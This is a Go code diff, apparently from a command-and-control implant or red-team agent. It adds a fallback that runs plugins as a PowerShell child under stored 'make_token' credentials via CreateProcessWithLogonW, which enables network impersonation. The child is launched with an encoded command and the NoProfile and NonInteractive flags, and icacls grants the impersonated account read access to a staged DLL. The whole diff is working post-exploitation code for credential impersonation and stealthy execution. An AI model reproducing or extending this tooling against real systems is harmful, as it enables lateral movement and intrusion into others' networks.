@@ -7,11 +7,15 @@ import (
 	"context"
 	"errors"
 	"fmt"
+	"io"
 	"net/http"
 	"os"
+	"os/exec"
 	"runtime"
 	"strings"
+	"syscall"
 	"time"
+	"unsafe"
 )
 
 // loadPluginPEPowershellHost executes a plugin from a memory-hosted session
@@ -77,6 +81,11 @@ func loadPluginPEPowershellHostContext(ctx context.Context, client *http.Client,
 	cmd.Stdout = &stdout
 	cmd.Stderr = &stderr
 	if err := runPluginCommand(cmd); err != nil {
+		if errors.Is(err, errPluginNeedsLogon) {
+			args := []string{executable, "-NoLogo", "-NoProfile", "-NonInteractive",
+				"-EncodedCommand", winrmEncodedCommand(script)}
+			return runPluginWithLogonW(ctx, args, cmd.Stdin)
+		}
 		if errors.Is(ctx.Err(), context.DeadlineExceeded) {
 			return "", fmt.Errorf("plugin timed out after %s", pluginRunTimeout)
 		}
@@ -118,6 +127,23 @@ func loadPluginPEPowershellLibraryHost(ctx context.Context, data []byte, exportN
 	cmd.Stdout = &stdout
 	cmd.Stderr = &stderr
 	if err := runPluginCommand(cmd); err != nil {
+		if errors.Is(err, errPluginNeedsLogon) {
+			// The child will run as the make_token identity which may lack
+			// read access to the staged DLL. Grant explicit read permission.
+			tokenMu.Lock()
+			creds := spawnCredentials
+			tokenMu.Unlock()
+			identity := creds.user
+			if creds.domain != "" {
+				identity = creds.domain + `\` + creds.user
+			}
+			if icaclsErr := exec.Command("icacls", path, "/grant", identity+":R").Run(); icaclsErr != nil {
+				return "", fmt.Errorf("grant plugin read access to %s: %w", identity, icaclsErr)
+			}
+			args := []string{executable, "-NoLogo", "-NoProfile", "-NonInteractive",
+				"-EncodedCommand", winrmEncodedCommand(script)}
+			return runPluginWithLogonW(ctx, args, strings.NewReader(input))
+		}
 		if errors.Is(ctx.Err(), context.DeadlineExceeded) {
 			return "", fmt.Errorf("plugin timed out after %s", pluginRunTimeout)
 		}
@@ -135,4 +161,150 @@ func loadPluginPEPowershellLibraryHost(ctx context.Context, data []byte, exportN
 	// an eager removal shortens the window.
 	_ = os.Remove(path)
 	return strings.TrimRight(stdout.String(), "\x00\r\n"), nil
+}
+
+// procWriteFileK writes stdin data to the plugin child's pipe handle.
+var procWriteFileK = spawnasKernel32.NewProc("WriteFile")
+
+// createInheritableReadPipe creates a pipe where the read end is inheritable
+// (for a child process's stdin) and the write end stays with the parent.
+func createInheritableReadPipe() (readH, writeH syscall.Handle, err error) {
+	sa := struct {
+		nLength              uint32
+		lpSecurityDescriptor uintptr
+		bInheritHandle       int32
+	}{bInheritHandle: 1}
+	sa.nLength = uint32(unsafe.Sizeof(sa))
+	r, _, callErr := procCreatePipeK.Call(
+		uintptr(unsafe.Pointer(&readH)),
+		uintptr(unsafe.Pointer(&writeH)),
+		uintptr(unsafe.Pointer(&sa)),
+		0,
+	)
+	if r == 0 {
+		return 0, 0, fmt.Errorf("CreatePipe: %w", callErr)
+	}
+	// Make the write end non-inheritable so only the parent writes.
+	if ok, _, callErr := procSetHandleInfo.Call(uintptr(writeH), handleFlagInherit, 0); ok == 0 {
+		procCloseHandleK.Call(uintptr(readH))
+		procCloseHandleK.Call(uintptr(writeH))
+		return 0, 0, fmt.Errorf("SetHandleInformation: %w", callErr)
+	}
+	return readH, writeH, nil
+}
+
+// runPluginWithLogonW runs a plugin child under the stored make_token
+// credentials using CreateProcessWithLogonW. This fallback handles the case
+// where make_token is active but SeAssignPrimaryTokenPrivilege is absent
+// (typical for WMI-deployed agents with a network logon session). The child
+// uses LOGON_NETCREDENTIALS_ONLY (type-9 logon) to preserve the original
+// make_token semantics: the local identity is the agent's process account,
+// and the network identity is the alternate credentials. This avoids
+// requiring interactive logon rights on the target and does not deposit
+// full credentials in LSASS.
+func runPluginWithLogonW(ctx context.Context, args []string, stdin io.Reader) (string, error) {
+	tokenMu.Lock()
+	creds := spawnCredentials
+	tokenMu.Unlock()
+	if creds.user == "" {
+		return "", errors.New("no stored credentials for plugin logon fallback")
+	}
+
+	userPtr, domainPtr, passwordPtr, err := logonCredentialPointers(creds.user, creds.domain, creds.password)
+	if err != nil {
+		return "", err
+	}
+	if len(args) == 0 {
+		return "", errors.New("plugin logon fallback requires a command")
+	}
+	execPtr, err := syscall.UTF16PtrFromString(args[0])
+	if err != nil {
+		return "", fmt.Errorf("encode executable: %w", err)
+	}
+	cmdLine, err := syscall.UTF16PtrFromString(buildWindowsCmdLine(args))
+	if err != nil {
+		return "", fmt.Errorf("encode command line: %w", err)
+	}
+
+	// Stdin pipe: read end inheritable (child reads), write end non-inheritable.
+	stdinReadH, stdinWriteH, err := createInheritableReadPipe()
+	if err != nil {
+		return "", fmt.Errorf("plugin logon stdin pipe: %w", err)
+	}
+
+	// Stdout+stderr pipe: write end inheritable (child writes), read end non-inheritable.
+	stdoutReadH, stdoutWriteH, err := createInheritablePipe()
+	if err != nil {
+		procCloseHandleK.Call(uintptr(stdinReadH))
+		procCloseHandleK.Call(uintptr(stdinWriteH))
+		return "", fmt.Errorf("plugin logon stdout pipe: %w", err)
+	}
+	defer procCloseHandleK.Call(uintptr(stdoutReadH))
+
+	si := spawnasStartupInfoW{
+		Cb:        uint32(unsafe.Sizeof(spawnasStartupInfoW{})),
+		Flags:     startfUseStdHandles,
+		StdInput:  stdinReadH,
+		StdOutput: stdoutWriteH,
+		StdError:  stdoutWriteH,
+	}
+	var pi spawnasProcessInformation
+	envBlock := buildEnvBlock(os.Environ())
+	flags := uint32(createUnicodeEnv | normalPriorityClassFlag)
+
+	r, _, callErr := procCreateProcessWithLogonW.Call(
+		uintptr(unsafe.Pointer(userPtr)),
+		uintptr(unsafe.Pointer(domainPtr)),
+		uintptr(unsafe.Pointer(passwordPtr)),
+		logonNetcredentialsOnly,
+		uintptr(unsafe.Pointer(execPtr)),
+		uintptr(unsafe.Pointer(cmdLine)),
+		uintptr(flags),
+		uintptr(unsafe.Pointer(&envBlock[0])),
+		0,
+		uintptr(unsafe.Pointer(&si)),
+		uintptr(unsafe.Pointer(&pi)),
+	)
+	// Close child-side pipe ends; the child inherited copies at creation.
+	procCloseHandleK.Call(uintptr(stdinReadH))
+	procCloseHandleK.Call(uintptr(stdoutWriteH))
+	if r == 0 {
+		procCloseHandleK.Call(uintptr(stdinWriteH))
+		return "", fmt.Errorf("plugin logon fallback: CreateProcessWithLogonW: %w", callErr)
+	}
+	defer procCloseHandleK.Call(uintptr(pi.Process))
+	defer procCloseHandleK.Call(uintptr(pi.Thread))
+
+	// Feed stdin in a goroutine to avoid deadlock when the child's stdout
+	// buffer fills before all stdin data has been consumed.
+	go func() {
+		defer procCloseHandleK.Call(uintptr(stdinWriteH))
+		buf := make([]byte, 65536)
+		for {
+			n, readErr := stdin.Read(buf)
+			if n > 0 {
+				var written uint32
+				ok, _, _ := procWriteFileK.Call(
+					uintptr(stdinWriteH),
+					uintptr(unsafe.Pointer(&buf[0])),
+					uintptr(n),
+					uintptr(unsafe.Pointer(&written)), 0)
+				if ok == 0 {
+					return
+				}
+			}
+			if readErr != nil {
+				return
+			}
+		}
+	}()
+
+	out, err := collectRunasOutput(ctx, pi.Process, stdoutReadH)
+	if err != nil {
+		if state, _, _ := procWaitSingleObject.Call(uintptr(pi.Process), 0); state == 258 {
+			procTerminateProcess.Call(uintptr(pi.Process), 1)
+			procWaitSingleObject.Call(uintptr(pi.Process), 5000)
+		}
+	}
+	return strings.TrimRight(out, "\x00\r\n"), err
 }
